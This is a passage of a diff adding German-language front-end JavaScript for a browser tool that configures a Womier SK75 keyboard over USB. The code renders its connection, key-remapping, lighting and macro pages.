+  const links = !Z.verbunden ? "Nur der Aufdruck. Kein Stand, weil keine Verbindung." : !Z.entsperrt ? "Nur der Aufdruck. Zum Lesen der Belegung Fn + Esc drücken." : vor ? `Vorschau „${kurz(profile()[Z.blick].n, 34)}“: ${vor.size > 1 ? vor.size + " Tasten anders" : vor.size ? "1 Taste anders" : "keine Taste anders"}` : seite === "tasten" ? (Z.test ? `Tastentest: ${Z.test.size} von 82 Tasten gedrückt` : `Ebene ${e + 1} ${ebenen[e].n} · gelesen 18:42:09`) : seite === "makros" ? "Helle Taste = Auslöser des gewählten Makros" : "Ebene 1 Basis";
+  b.unten.replaceChildren(h("span", {}, links), h("span", { class: "dehn" }), art("licht", lt));
+}
+const kurz = (s, n) => (s.length > n ? s.slice(0, n - 1) + "…" : s);
+let bildzeit = 0; const stillt = null;
+function maleLicht(t) {
+  const name = ["", "tasten", "licht", "makros", "profile"][Z.seite], b = bretter[name]; if (!b) return;
+  b.el.style.setProperty("--deck", name === "licht" ? 1 : .62);
+  const vorschau = name === "profile" && Z.blick != null ? profile()[Z.blick] : null;
+  const L = vorschau ? { an: true, sat: 230, val: 200, speed: 48, ...vorschau.l } : Z.licht;
+  b.tasten.forEach((el, i) => {
+    let f = "#120516";
+    if (Z.verbunden) {
+      if (vorschau?.einzel) f = GRUPPEN[vorschau.einzel].includes(i) ? "#f7a3dc" : "#120516";
+      else if (Z.einzelAn && !vorschau) f = Z.einzel.get(i) || (Z.rest === "dunkel" ? "#120516" : Z.grund);
+      else if (L.an) f = rgb(effektfarbe(L.effekt, i, t, L));
+    }
+    el.firstElementChild.style.setProperty("--l", f);
+  });
+}
+
+/* ---------- Seiten ---------- */
+const SEITEN = [["anschluss", "Anschluss", "anschluss"], ["tasten", "Tasten", "tasten"], ["licht", "Licht", "licht"], ["makros", "Makros", "makros"], ["profile", "Profile", "profile"]];
+const S = {};
+SEITEN.forEach(([id]) => {
+  const kopf = h("div", { class: "kopf" }), panel = h("aside", { class: "panel", "aria-label": "Einstellungen" });
+  const mitte = h("div", { class: "mitte" }, id === "anschluss" ? h("div", { class: "scan", id: "scan", tabindex: 0 }) : brett(id, id === "tasten" ? waehleTasten : id === "licht" ? waehleLicht : id === "makros" ? waehleAusloeser : null));
+  S[id] = { kopf, panel, mitte, el: h("section", { class: "seite", "aria-label": id }, kopf, mitte, panel) };
+  $("#bahn").append(S[id].el);
+});
+/* Hauptknopf: immer rechts oben, ein Knopf je Ansicht */
+function kopfzeile(id, links, menue, haupt) {
+  const m = menue && h("button", { class: "knopf still rund", "aria-label": "Mehr", title: "Mehr", onclick: (e) => zeigeMenue(e.currentTarget, menue) }, ico("mehr"));
+  const k = h("button", { class: "knopf haupt", disabled: haupt.aus, onclick: haupt.tu }, haupt.z != null ? h("span", { class: "zahl" }, String(haupt.z)) : haupt.i && ico(haupt.i), haupt.t);
+  S[id].kopf.replaceChildren(...[...links, h("span", { class: "dehn" }), m, k].filter(Boolean)); S[id].tu = haupt.aus ? null : haupt.tu;
+}
+function fuelle(id, ...teile) { const p = S[id].panel, alt = $(".rollt", p)?.scrollTop, fok = p.contains(document.activeElement) ? document.activeElement.dataset.f : null; p.replaceChildren(...teile.flat().filter(Boolean)); if (alt) $(".rollt", p).scrollTop = alt; if (fok) $(`[data-f="${CSS.escape(fok)}"]`, p)?.focus(); }
+const seg = (liste, an, tu, was) => h("div", { class: "seg", role: "group", "aria-label": was }, liste.map(([k, ...t]) => h("button", { "aria-pressed": String(k === an), onclick: () => tu(k) }, t)));
+
+/* Anschluss */
+function maleAnschluss() {
+  const s = $("#scan"), v = Z.verbunden, z = [];
+  z.push(h("div", {}, `hirte scan · 30.12.2026 ${v ? "18:42:07" : zeit()}`));
+  if (!v) z.push(h("div", { class: "leise" }, "Gesucht: Womier SK75, USB 320F:5055"), h("table", {}, h("tr", {}, ["Anschluss", "Zustand", "Dienst"].map((x) => h("th", {}, x))), h("tr", {}, h("td", {}, "–"), h("td", {}, "nicht gefunden"), h("td", {}, "–"))),
+    h("div", {}, "0 von 2 Anschlüssen freigegeben, 0 Pakete gesendet."), h("div", { class: "paare" }, h("dt", {}, "1"), h("dd", {}, "Tastatur mit dem Kabel anstecken und auf USB stellen (Fn + Pos1)."), h("dt", {}, "2"), h("dd", {}, "„Scannen“ drücken. Der Browser fragt zweimal, einmal je Anschluss."), h("dt", {}, "3"), h("dd", {}, "Beide Male die Tastatur wählen. Die Reihenfolge ist egal, Hirte erkennt selbst, welcher welcher ist.")));
+  else z.push(h("div", { class: "leise" }, "Gesucht: Womier SK75, USB 320F:5055. Gefunden: 2 Anschlüsse in 71 ms"),
+    h("table", {}, h("tr", {}, ["Anschluss", "Zustand", "Dienst", "Antwort", "Erkannt an"].map((x) => h("th", {}, x))),
+      h("tr", {}, h("td", {}, "1"), h("td", {}, "offen"), h("td", {}, art("licht", "Konsole · SMP")), h("td", {}, "11 ms"), h("td", {}, "Gruppe 67 antwortet, Protokoll 1")),
+      h("tr", {}, h("td", {}, "2"), h("td", {}, Z.entsperrt ? "offen" : "gesperrt"), h("td", {}, art("tasten", "Studio · RPC")), h("td", {}, "14 ms"), h("td", {}, "meldet sich als „SK75 ISO“"))),
+    h("dl", { class: "paare" }, [["Firmware", "ZMK, Einstellungen Version 1"], ["Einstellungen", "23 gemeldet, 2 davon nur lesbar"], ["Effekte", "12: " + EFFEKTE.map((e) => EFFEKTNAME[e]).join(", ")], ["Tasten", Z.entsperrt ? "82, 4 Ebenen (2 belegt, 2 frei)" : "erst nach Fn + Esc lesbar"], ["Makros", "keine zur Laufzeit"], ["Antwortzeit", "10 Messungen: kürzeste 8, mittlere 11, längste 17 ms"]].map(([a, b]) => [h("dt", {}, a), h("dd", {}, b)])),
+    h("div", { style: "margin-top:16px" }, "Scan fertig: 1 Tastatur, 2 Anschlüsse, 0 Fehler."));
+  s.replaceChildren(...z);
+  kopfzeile("anschluss", [h("div", { class: "zustand " + (v ? (Z.entsperrt ? "gut" : "offen") : "") }, ico(v ? (Z.entsperrt ? "offen" : "schloss") : "anschluss"), v ? (Z.entsperrt ? "Verbunden, Tasten frei zum Bearbeiten" : "Verbunden, Tasten gesperrt") : "Nicht verbunden")],
+    v ? [["Trennen", "zu", () => zustand("getrennt")], ["Anschlüsse vergessen", "weg", () => melde("Im Entwurf ohne Wirkung", "warn"), true]] : null,
+    { t: v ? "Neu scannen" : "Scannen", i: "suche", tu: () => { if (!v) zustand("gesperrt"); else { smp(67, 0, false, {}, { rc: 0, v: 1, n: 23, fx: EFFEKTE, rev: 6 }, 11, "verbindung"); melde("Scan fertig: 2 Anschlüsse", "ok"); } } });
+  const mini = h("div", { class: "brett mini", "aria-hidden": "true" }, T.map((t) => h("div", { class: "taste" + (t.l === "Enter" ? " enter" : "") + (!Z.entsperrt && v && (t.l === "Fn" || t.l === "Esc") ? " zeig" : ""), style: `--x:${t.x};--y:${t.y};--w:${t.w};--h:${t.h}` }, h("span", { class: "kappe" }))));
+  fuelle("anschluss", h("div", { class: "rollt" }, h("h2", {}, !v ? "Danach: Fn + Esc" : Z.entsperrt ? "Bearbeiten ist frei" : "Jetzt Fn + Esc drücken"),
+    h("div", { class: "griff2" }, h("span", { class: "capz" }, "Fn"), h("span", {}, "halten, dann"), h("span", { class: "capz" }, "Esc")), mini,
+    v ? h("div", { class: "zustand " + (Z.entsperrt ? "gut" : "offen") }, ico(Z.entsperrt ? "ok" : "uhr"), Z.entsperrt ? "Hat geklappt, 18:42:09" : "Hirte wartet auf die Tastatur") : null,
+    h("ul", { class: "zeilen" }, [["Tasten ändern", Z.entsperrt && v], ["Licht einstellen", v], ["Profile ansehen", true]].map(([a, ok]) => h("li", {}, a, h("span", { class: "status" }, ico(ok ? "ok" : "schloss"), ok ? "geht" : v ? "braucht Fn + Esc" : "braucht Kabel")))),
+    v && h("p", { class: "hinweis" }, "Gilt, bis die Tastatur getrennt wird oder sich wieder sperrt.")));
+}
+
+/* Tasten */
+function merke() { Z.undo.push(new Map(Z.wartet)); if (Z.undo.length > 60) Z.undo.shift(); Z.redo = []; }
+function belege(b) {
+  if (!Z.gewaehlt.size) return melde("Erst eine Taste wählen", "warn");
+  merke(); Z.gewaehlt.forEach((p) => { const k = Z.ebene + ":" + p, o = karte[Z.ebene][p]; o.l === b.l && o.s === b.s && o.p === b.p && o.b === b.b ? Z.wartet.delete(k) : Z.wartet.set(k, b); }); male();
+}
+function rueck(von, nach) { if (!von.length || Z.schreibt) return; nach.push(new Map(Z.wartet)); Z.wartet = von.pop(); male(); melde(von === Z.undo ? "Rückgängig gemacht" : "Wiederholt", "ok"); }
+function waehleTasten(liste, dazu, einzeln) {
+  if (Z.test || !Z.entsperrt || !Z.verbunden) return;
+  if (dazu) liste.forEach((i) => (einzeln && Z.gewaehlt.has(i) ? Z.gewaehlt.delete(i) : Z.gewaehlt.add(i))); else Z.gewaehlt = new Set(liste);
+  maleTasten();
+}
+const wo = (k) => { const [e, p] = k.split(":"); return `${T[p].l} · Ebene ${+e + 1}`; };
+function maleTasten() {
+  const n = Z.wartet.size, frei = Z.verbunden && Z.entsperrt;
+  kopfzeile("tasten", [seg(ebenen.map((e, i) => [i, h("span", { class: "pixel" }, String(i + 1)), e.n]), Z.ebene, (i) => { Z.ebene = i; male(); }, "Ebene"),
+    h("button", { class: "knopf still rund", "aria-label": "Rückgängig", title: "Rückgängig (Strg + Z)", disabled: !Z.undo.length, onclick: () => rueck(Z.undo, Z.redo) }, ico("zurueck")),
+    h("button", { class: "knopf still rund", "aria-label": "Wiederholen", title: "Wiederholen (Strg + Y)", disabled: !Z.redo.length, onclick: () => rueck(Z.redo, Z.undo) }, ico("vor"))],
+    [[Z.test ? "Tastentest beenden" : "Tastentest", "tasten", () => { Z.test = Z.test ? null : new Set(); male(); }], ["Alle Tasten der Ebene wählen", "ok", () => { Z.gewaehlt = new Set(GRUPPEN.Alle); male(); }], ["Alle Änderungen verwerfen", "weg", () => { merke(); Z.wartet.clear(); Z.abbruch = null; male(); }, true]],
+    !Z.verbunden ? { t: "Verbinden", i: "anschluss", tu: () => geheZu(0) } : !Z.entsperrt ? { t: "Freigeben", i: "schloss", tu: () => geheZu(0) } : Z.abbruch ? { t: "Neu verbinden", i: "anschluss", tu: weiterNachAbbruch } : Z.schreibt ? { t: "wird geschrieben", z: `${Z.bestaetigt}/${Z.bestaetigt + n}`, aus: true } : n ? { t: n === 1 ? "Änderung speichern" : "Änderungen speichern", z: n, tu: speichere } : { t: "Alles gespeichert", i: "ok", aus: true });
+  maleBrett("tasten");
+  if (Z.abbruch) return fuelle("tasten", h("div", { class: "fehlerkopf", role: "alert" }, ico("warn"), h("div", {}, h("b", {}, "Schreiben abgebrochen"), `Verbindung weg bei ${wo(Z.abbruch.halt)}. Dauerhaft gespeichert ist noch nichts.`)),
+    h("div", { class: "rollt" }, h("p", { class: "hinweis" }, h("span", {}, h("b", {}, "Kabel prüfen, dann „Neu verbinden“."), " Hirte liest die Tasten neu ein und schreibt nur, was fehlt.")), h("ul", { class: "zeilen kante" }, Z.abbruch.liste.map((x) => h("li", {}, h("span", { class: "wo", style: "width:auto;white-space:nowrap" }, wo(x.k)), h("span", { class: "status " + (x.ok ? "a-tasten" : x.k === Z.abbruch.halt ? "a-fehler" : "") }, ico(x.ok ? "ok" : x.k === Z.abbruch.halt ? "zu" : "uhr"), x.ok ? "bestätigt" : x.k === Z.abbruch.halt ? "abgebrochen" : "wartet"))))));
+  if (Z.test) return fuelle("tasten", h("div", { class: "rollt" }, h("h2", {}, "Tastentest"), h("p", { class: "hinweis" }, "Jede Taste einmal drücken. Gedrückte werden hell, geprüfte bleiben petrol. Fn meldet sich nicht beim Rechner und lässt sich so nicht prüfen."), h("div", { class: "pixel", style: "font-size:64px" }, `${Z.test.size}/82`), h("button", { class: "knopf", onclick: () => { Z.test = null; male(); } }, "Beenden")));
+  if (!frei) return fuelle("tasten", h("div", { class: "rollt" }, h("h2", {}, Z.verbunden ? "Tasten sind gesperrt" : "Keine Verbindung"), h("p", { class: "hinweis" }, Z.verbunden ? "Fn + Esc auf der Tastatur drücken. Vorher gibt sie die Belegung nicht heraus, deshalb steht hier nur der Aufdruck." : "Tastatur anstecken und unter „Anschluss“ scannen."), Z.verbunden ? h("div", { class: "griff2" }, h("span", { class: "capz" }, "Fn"), h("span", {}, "halten, dann"), h("span", { class: "capz" }, "Esc")) : null, n ? h("p", { class: "hinweis" }, h("span", {}, h("b", {}, `${n} Änderungen warten`), " und gehen nicht verloren.")) : null));
+  const g = [...Z.gewaehlt]; if (!g.length) return fuelle("tasten", h("div", { class: "rollt" }, h("h2", {}, "Keine Taste gewählt"), h("p", { class: "hinweis" }, "Taste anklicken. Mehrere: Rahmen aufziehen oder Strg halten.")));
+  const p = g[0], alt = karte[Z.ebene][p], neu = Z.wartet.get(Z.ebene + ":" + p), jetztB = neu || alt, eins = g.length === 1;
+  const tab = Z.belegtab, wahl = (liste, k = "") => h("div", { class: "wahl " + k }, liste.map((b) => h("button", { "data-f": "w" + b.t, title: b.t, "aria-label": b.t, "aria-pressed": String(eins && jetztB.b === b.b && jetztB.p === b.p), onclick: () => waehle(b) }, k === "zwei" ? b.t : (/^[↑↓←→]$/.test(b.l) ? ico({ "↑": "hoch", "↓": "runter", "←": "links", "→": "rechts" }[b.l]) : b.l))));
+  const rang = (t) => (/^[A-ZÄÖÜ]$/.test(t.l) ? 0 : /^\d$/.test(t.l) ? 1 : t.l.length === 1 ? 2 : 3);
+  const MODS = [["Strg", 1], ["Shift", 2], ["Alt", 4], ["Win", 8]], ZEICHEN = T.filter((t) => t.hid && !["Leertaste", "Feststell", "Shift R", "Bild ↑", "Bild ↓"].includes(t.l) && !/^F\d/.test(t.l)).sort((a, b) => rang(a) - rang(b) || a.l.localeCompare(b.l, "de")).map((t) => kp(t.l, t.hid, t.s));
+  function waehle(b) {
+    if (tab === "Halten") { const t = Z.haltTeil === "getippt" ? { tipp: b } : { halt: b }; Z.halt = { ...(Z.halt || {}), ...t }; if (Z.halt.tipp && Z.halt.halt) belege({ l: Z.halt.tipp.l, s: Z.halt.halt.l, t: `${Z.halt.tipp.t}, gehalten ${Z.halt.halt.t}`, b: 7, p: Z.halt.halt.p & 255 }); else maleTasten(); return; }
+    if (tab === "Zeichen" && Z.mods.size) { const m = MODS.filter(([x]) => Z.mods.has(x)); belege({ l: m.map(([x]) => x).join(" ") + " " + b.l, t: [...m.map(([x]) => x), b.l].join(" + "), b: 3, p: b.p + m.reduce((s, [, w]) => s + w, 0) * 0x1000000 }); return; }
+    belege(b);
+  }
+  const inhalt = { Zeichen: () => [h("div", { class: "wahl vier", role: "group", "aria-label": "Zusatztasten" }, MODS.map(([m]) => h("button", { "data-f": "m" + m, "aria-pressed": String(Z.mods.has(m)), onclick: () => { Z.mods.has(m) ? Z.mods.delete(m) : Z.mods.add(m); maleTasten(); } }, m))), wahl(ZEICHEN), h("h3", {}, "F-Reihe"), wahl(T.filter((t) => /^F\d/.test(t.l)).map((t) => kp(t.l, t.hid)))],
+    Medien: () => [wahl(MEDIEN, "zwei"), h("p", { class: "hinweis" }, "Maustasten meldet diese Firmware nicht, deshalb fehlen sie hier.")],
+    Ebene: () => [wahl([1, 2, 3].map((e) => son(e === 1 ? "Fn" : "E " + (e + 1), `Ebene ${e + 1}, solange gehalten`, 6, e)), ""), h("h3", {}, "Umschalten"), wahl([1, 2, 3].map((e) => son("E " + (e + 1) + " an", `Ebene ${e + 1} an und aus`, 8, e)), ""), h("h3", {}, "Leer"), wahl([DURCH, son("aus", "ohne Funktion", 2)], "zwei")],
+    Halten: () => [h("div", { class: "wahl zwei" }, ["getippt", "gehalten"].map((x) => h("button", { "data-f": x, "aria-pressed": String(Z.haltTeil === x), onclick: () => { Z.haltTeil = x; maleTasten(); } }, x + ": " + ((x === "getippt" ? Z.halt?.tipp?.l : Z.halt?.halt?.l) || (jetztB.b === 7 ? (x === "getippt" ? jetztB.l : jetztB.s) : "wählen"))))), Z.haltTeil === "getippt" ? wahl(ZEICHEN) : wahl([kp("Strg", 0xe0), kp("Shift", 0xe1), kp("Alt", 0xe2), kp("Win", 0xe3), kp("AltGr", 0xe6)], "vier")],
+    Licht: () => wahl(LICHTB, "zwei"), Funk: () => wahl(FUNK, "zwei") }[tab]();
+  fuelle("tasten", h("div", { class: "rollt" },
+    h("div", { class: "jetzt" }, h("span", { class: "capi" }, eins ? (T[p].l.length > 6 ? kurz(T[p].l, 7) : T[p].l) : h("span", { class: "pixel", style: "font-size:32px" }, String(g.length))), h("dl", {}, eins ? [h("dt", {}, "gilt"), h("dd", {}, alt.t), h("dt", {}, "wartet"), h("dd", { class: neu ? "a-tasten" : "leise" }, neu ? neu.t : "nichts")] : [h("dt", {}, "gewählt"), h("dd", {}, g.map((i) => T[i].l).join(", ")), h("dt", {}, "Ebene"), h("dd", {}, `${Z.ebene + 1} ${ebenen[Z.ebene].n}`)])),
+    h("div", { class: "tabs", role: "group", "aria-label": "Art der Belegung" }, ["Zeichen", "Medien", "Ebene", "Halten", "Licht", "Funk"].map((x) => h("button", { "data-f": "t" + x, "aria-pressed": String(tab === x), onclick: () => { Z.belegtab = x; maleTasten(); } }, x))), inhalt));
+}
+
+/* Schreiben: Schaf für Schaf durchs Gatter, erst nach bestätigtem Zurücklesen */
+const warte = (t) => new Promise((r) => setTimeout(r, t));
+async function speichere() {
+  if (Z.schreibt || !Z.wartet.size) return; Z.schreibt = true; Z.bestaetigt = 0; const n = Z.wartet.size; Z.undo = []; Z.redo = []; male();
+  for (const [k, b] of [...Z.wartet]) {
+    const [e, p] = k.split(":").map(Number); bindung(e, p, b); await warte(Math.min(260, 3200 / n));
+    laufe(); karte[e][p] = b; Z.wartet.delete(k); Z.bestaetigt++; maleTasten(); maleWeide(); kapsel();
+  }
+  await warte(180);
+  studio("save_changes", "", pbm(5, pbv(4, 1)), "dauerhaft gespeichert", pbm(5, pbm(4, pbv(1, 1))), 63);
+  Z.schreibt = false; Z.bestaetigt = 0; Z.gesichert = zeit(); male(); melde(n === 1 ? "1 Taste gespeichert" : `${n} Tasten gespeichert`, "ok");
+}
+function laufe() {
+  const s = $("#weide .links .schaf:last-child svg"), g = $("#weide .rechts"); if (!s || ruhig.matches) return; const a = s.getBoundingClientRect(), z = g.getBoundingClientRect(), k = h("div", { class: "laeufer", style: `left:${a.left}px;top:${a.top}px` }, s.cloneNode(true)); document.body.append(k);
+  k.animate([{ transform: "none", opacity: 1 }, { transform: `translateX(${z.left - a.left - 10}px)`, opacity: 1, offset: .8 }, { transform: `translateX(${z.left - a.left + 14}px)`, opacity: 0 }], { duration: 420, easing: "cubic-bezier(.77,0,.175,1)" }).finished.then(() => k.remove());
+}
+function brichAb() {
+  const l = [...Z.wartet]; if (l.length < 3) return; const m = Math.min(4, l.length - 2), liste = l.map(([k], i) => ({ k, ok: i < m }));
+  l.slice(0, m).forEach(([k, b]) => { const [e, p] = k.split(":").map(Number); bindung(e, p, b); karte[e][p] = b; Z.wartet.delete(k); });
+  const [e, p] = l[m][0].split(":").map(Number); studio("set_layer_binding", `${wo(l[m][0])} = ${l[m][1].t}`, pbm(5, pbm(2, [...pbv(1, e), ...pbv(2, p), ...pbm(3, [...pbv(1, l[m][1].b * 2), ...pbv(2, l[m][1].p)])])), "", null, 0);
+  logT += 1; fehlerlog(`keine Antwort auf ${wo(l[m][0])}, Gerät abgemeldet`); Z.abbruch = { halt: l[m][0], liste }; Z.bestaetigt = m;
+}
+function weiterNachAbbruch() { Z.abbruch = null; studio("get_keymap", "neu einlesen", pbm(5, pbv(1, 1)), "4 Ebenen, 82 Tasten je Ebene", pbm(5, pbm(1, pbm(1, pbv(1, 0)))), 46); speichere(); }
+
+/* Licht: gilt sofort */
+let sendezeit; const spaeter = {};
+function lichtwert(k, v) { Z.licht[k] = v; Z.einzelAn = false; if (!Z.verbunden) return; clearTimeout(spaeter[k]); spaeter[k] = setTimeout(() => setze("rgb." + (k === "an" ? "on" : k), v), 180); }
+function sendeEinzel() {
+  Z.einzelAn = Z.einzel.size > 0 || Z.rest !== "dunkel"; if (!Z.verbunden) return; clearTimeout(sendezeit);
+  sendezeit = setTimeout(() => { Z.lichtzeit = zeit(); const [r, g, b] = Z.rest === "dunkel" ? [0, 0, 0] : hexrgb(Z.grund); smp(65, 1, true, { r, g, b }, { rc: 0 }, ms()); smp(65, 0, true, { px: new Uint8Array([...Z.einzel].flatMap(([i, f]) => [i, ...hexrgb(f)])) }, { rc: 0 }, ms()); maleBrett("licht"); }, 160);
+}
+function waehleLicht(liste, dazu, einzeln) { if (Z.lichtart !== "einzel") return; if (dazu) liste.forEach((i) => (einzeln && Z.lichtwahl.has(i) ? Z.lichtwahl.delete(i) : Z.lichtwahl.add(i))); else Z.lichtwahl = new Set(liste); maleLichtseite(); }
+const faerbe = (f) => { if (f) Z.farbe = f; if (!Z.lichtwahl.size) return melde("Erst Tasten wählen", "warn"); Z.lichtwahl.forEach((i) => (f ? Z.einzel.set(i, f) : Z.einzel.delete(i))); sendeEinzel(); maleLichtseite(); };
+const FARBEN = [["Rosa", "#f7a3dc"], ["Petrol", "#5fd0c8"], ["Ocker", "#e9b852"], ["Weiß", "#ffffff"], ["Blau", "#5c8dff"], ["Grün", "#7ee06a"], ["Violett", "#a06bff"], ["Orange", "#ff9a3d"], ["Rot", "#ff3b30"], ["Eis", "#bfeaff"], ["Tinte", "#2433b8"]];
+function maleLichtseite() {
+  const L = Z.licht, an = Z.verbunden;
+  kopfzeile("licht", [seg([["effekt", "Effekt"], ["einzel", "Einzelne Tasten"]], Z.lichtart, (k) => { Z.lichtart = k; if (k === "einzel" && Z.einzel.size) sendeEinzel(); if (k === "effekt" && Z.einzelAn) { Z.einzelAn = false; smp(65, 2, true, {}, { rc: 0 }, ms()); } male(); }, "Art"),
+    h("button", { class: "schalter", role: "switch", "aria-checked": String(L.an), onclick: () => { lichtwert("an", !L.an); male(); } }, h("i"), "Licht"), h("span", { class: "art " + (an ? "" : "leise") }, ico(an ? "ok" : "warn"), an ? "gilt sofort, ohne Speichern" : "nicht verbunden")],
+    [["Vorlage laden", "rein", () => melde("Vorlagen: " + Z.vorlagen.join(", "), "licht")], ["Einzelne Farben löschen", "weg", () => { Z.einzel.clear(); Z.lichtwahl.clear(); sendeEinzel(); male(); }], ["Licht auf Werkseinstellung", "weg", () => dialogFrage("Licht zurücksetzen?", "Effekt, Farben und alle Lichteinstellungen gehen auf den Stand der Firmware zurück. Tasten und Profile bleiben.", [["Zurücksetzen", () => { Object.assign(Z.licht, { effekt: "solid", hue: 0, sat: 255, val: 200, speed: 32 }); male(); }]]), true]],
+    { t: "Als Vorlage sichern", i: "plus", aus: Z.lichtart === "einzel" && !Z.einzel.size, tu: () => { Z.vorlagen.push("Vorlage " + (Z.vorlagen.length + 1)); melde("Als Vorlage gesichert", "ok"); male(); } });
+  maleBrett("licht");
+  if (Z.lichtart === "einzel") return fuelle("licht", h("div", { class: "rollt" },
+    h("p", { class: "hinweis" }, ico("uhr"), h("span", {}, h("b", {}, "Leuchtet nur, solange Hirte offen ist."), ` 30 Sekunden nach dem letzten Befehl kehrt die Tastatur zu „${EFFEKTNAME[L.effekt]}“ zurück.`)),
+    h("div", { class: "zeile" }, h("b", {}, Z.lichtwahl.size ? `${Z.lichtwahl.size} gewählt` : "Tasten wählen"), h("span", { class: "leise klein" }, "klicken oder aufziehen")),
+    h("div", { class: "wahl", style: "grid-template-columns:repeat(3,1fr)" }, Object.entries(GRUPPEN).map(([n, g]) => h("button", { "data-f": "g" + n, "aria-pressed": String(g.length === Z.lichtwahl.size && g.every((i) => Z.lichtwahl.has(i))), onclick: () => { Z.lichtwahl = new Set(g); maleLichtseite(); } }, n))),
+    h("div", { class: "farben" }, FARBEN.map(([n, f]) => h("button", { "data-f": n, style: "--f:" + f, "aria-label": n, title: n, onclick: () => faerbe(f) }, Z.farbe === f ? ico("ok") : "")), h("label", { title: "Eigene Farbe" }, ico("stift"), h("input", { type: "color", value: Z.farbe, "aria-label": "Eigene Farbe", onchange: (e) => faerbe(e.target.value) }))),
+    h("div", { class: "zeile kante" }, "Alle übrigen", h("div", { class: "seg" }, [["dunkel", "dunkel"], ["farbe", "Grundfarbe"]].map(([k, t]) => h("button", { "data-f": "r" + k, "aria-pressed": String(Z.rest === k), onclick: () => { Z.rest = k; sendeEinzel(); maleLichtseite(); } }, t)))),
+    h("h3", {}, "Vorlagen"), h("ul", { class: "liste" }, Z.vorlagen.map((v) => h("li", {}, h("button", { class: "name", onclick: () => { Z.einzel = new Map([...pos(..."WASD")].map((i) => [i, "#f7a3dc"])); sendeEinzel(); male(); } }, ico("licht"), h("span", { class: "t" }, v)))))));
+  const r = (k, n, max, spur, min = 0) => h("label", { class: "regler" }, n, h("input", { type: "range", min, max, value: L[k], "data-f": k, style: "--spur:" + spur, oninput: (e) => { lichtwert(k, +e.target.value); e.target.parentElement.lastChild.value = e.target.value; maleBrett("licht"); maleWeide(); } }), h("output", {}, String(L[k])));
+  const zeileW = (n, opt, wert, key) => h("label", { class: "zeile" }, n, h("select", { class: "feld", onchange: () => { melde("Gilt sofort: " + n, "ok"); setze(key, wert); } }, opt.map((o) => h("option", { selected: o === wert }, o))));
+  fuelle("licht", h("div", { class: "rollt" }, h("div", { class: "wahl", style: "grid-template-columns:repeat(3,1fr)", role: "group", "aria-label": "Effekt" }, EFFEKTE.map((e) => h("button", { "data-f": e, "aria-pressed": String(L.effekt === e), onclick: () => { lichtwert("effekt", e); male(); } }, EFFEKTNAME[e]))),
+    r("hue", "Farbe", 255, "linear-gradient(90deg,#f00,#ff0,#0f0,#0ff,#00f,#f0f,#f00)"), r("sat", "Sättigung", 255, `linear-gradient(90deg,#ddd,${rgb(hsv(L.hue, 255, 255))})`), r("val", "Helligkeit", 255, `linear-gradient(90deg,#1c0921,${rgb(hsv(L.hue, L.sat, 255))})`, 16), r("speed", "Tempo", 255, "var(--tief)", 1),
+    h("h3", {}, "Verhalten"), zeileW("Nach dem Einschalten", ["letzter Effekt", ...EFFEKTE.map((e) => EFFEKTNAME[e])], "letzter Effekt", "rgb.boot_effect"), h("div", { class: "zeile" }, "Reihenfolge Fn + Enter", h("button", { class: "knopf", onclick: () => melde("Reihenfolge: alle 12 Effekte", "licht") }, "alle 12")), zeileW("In Ruhe nach", ["nie", "1 min", "5 min", "15 min"], "5 min", "rgb.idle_s"), zeileW("In Ruhe", ["aus", "gedimmt"], "gedimmt", "rgb.idle_mode"), zeileW("Akku: höchstens", ["volle Helligkeit", "Helligkeit 128", "Helligkeit 64"], "Helligkeit 128", "rgb.val_battery"), zeileW("Akku-Warnung auf Esc", ["aus", "unter 10 %", "unter 20 %"], "unter 10 %", "ind.bat_low"), zeileW("Feststelltaste", ["Taste leuchtet", "alles getönt", "aus"], "Taste leuchtet", "ind.caps_style"),
+    h("div", { class: "zeile" }, "Fn zeigt belegte Tasten", h("button", { class: "schalter", role: "switch", "aria-checked": "true", "aria-label": "Fn zeigt belegte Tasten", onclick: (e) => { const s = e.currentTarget, a = s.getAttribute("aria-checked") !== "true"; s.setAttribute("aria-checked", String(a)); setze("ind.fn_highlight", a); } }, h("i")))));
+}
+
+/* Makros */
+function waehleAusloeser(l) { const m = MAKROS.findIndex((x) => POS.get(x.k) === l[0]); if (m >= 0) { Z.makro = m; maleMakros(); } }
+const SCHRITT = { text: ["text", (v) => `„${v}“ tippen`], taste: ["tasten", (v) => v + " tippen"], runter: ["runter", (v) => v + " halten"], hoch: ["hoch", (v) => v + " loslassen"], pause: ["pause", (v) => v + " ms warten"] };
+function maleMakros() {
+  const m = MAKROS[Z.makro];
+  kopfzeile("makros", [h("div", { class: "vorschau" }, ico("warn"), "Vorschau: v0.5.1 kann keine Makros speichern. Sie kommen mit der eigenen Firmware.")], [["Umbenennen", "stift", () => melde("Im Entwurf ohne Wirkung", "warn")], ["Verdoppeln", "doppelt", () => melde("Im Entwurf ohne Wirkung", "warn")], ["Löschen …", "weg", () => dialogFrage(`„${m.n}“ löschen?`, `Der Auslöser ${m.t} ist danach wieder frei.`, [["Löschen", () => melde("Im Entwurf ohne Wirkung", "warn")]]), true]],
+    { t: Z.nimmt ? "Aufnahme beenden" : "Aufnehmen", i: Z.nimmt ? "ok" : "aufnahme", tu: () => { Z.nimmt = !Z.nimmt; if (Z.nimmt) { MAKROS.push({ n: "Neue Aufnahme", t: "kein Auslöser", k: "", s: [] }); Z.makro = MAKROS.length - 1; } maleMakros(); melde(Z.nimmt ? "Aufnahme läuft, einfach tippen" : "Aufnahme beendet", "makros"); } });
+  maleBrett("makros");
+  fuelle("makros", h("div", { class: "rollt" }, h("ul", { class: "liste" }, MAKROS.map((x, i) => h("li", { class: i === Z.makro ? "an" : "" }, h("button", { class: "name", title: x.n, "data-f": "k" + i, "aria-current": i === Z.makro ? "true" : null, onclick: () => { Z.makro = i; maleMakros(); } }, h("span", { class: "pixel", style: "font-size:22px" }, "M" + (i + 1)), h("span", { class: "t" }, x.n), h("span", { class: "r" }, x.t))))),
+    h("div", { class: "zeile kante" }, h("b", {}, m.s.length ? `${m.s.length} Schritte` : "Noch keine Schritte"), h("button", { class: "knopf", onclick: () => melde("Auslöser: Taste auf dem Bild anklicken", "makros") }, "Auslöser: " + m.t)),
+    m.s.length ? h("ol", { class: "schritte" }, m.s.map(([a, v], i) => h("li", {}, h("span", { class: "nr" }, String(i + 1)), ico(SCHRITT[a][0]), h("span", {}, SCHRITT[a][1](v))))) : h("p", { class: "hinweis" }, "Tasten drücken, Hirte schreibt sie mit Pausen auf."),
